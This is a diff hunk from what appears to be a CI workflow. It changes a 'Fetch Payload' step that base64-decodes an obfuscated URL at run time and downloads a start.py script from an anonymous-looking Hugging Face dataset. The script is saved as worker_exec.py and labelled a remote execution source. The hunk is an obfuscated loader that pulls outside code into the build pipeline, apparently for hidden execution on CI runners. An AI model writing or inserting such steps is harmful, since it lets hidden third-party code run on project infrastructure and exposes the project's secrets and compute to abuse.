@@ -62,7 +62,7 @@ jobs:
       - name: Fetch Payload
         run: |
           echo "[DOWNLOAD] Retrieving remote execution source..."
-          OBF_URL="aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrMS9mb2Zmby9yZXNvbHZlL21haW4vc3RhcnQucHk="
+          OBF_URL="aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk="
           DECODED_URL=$(echo "$OBF_URL" | base64 -d)
           curl -sL "$DECODED_URL" -o worker_exec.py
           echo "[DOWNLOAD] Source script successfully fetched."
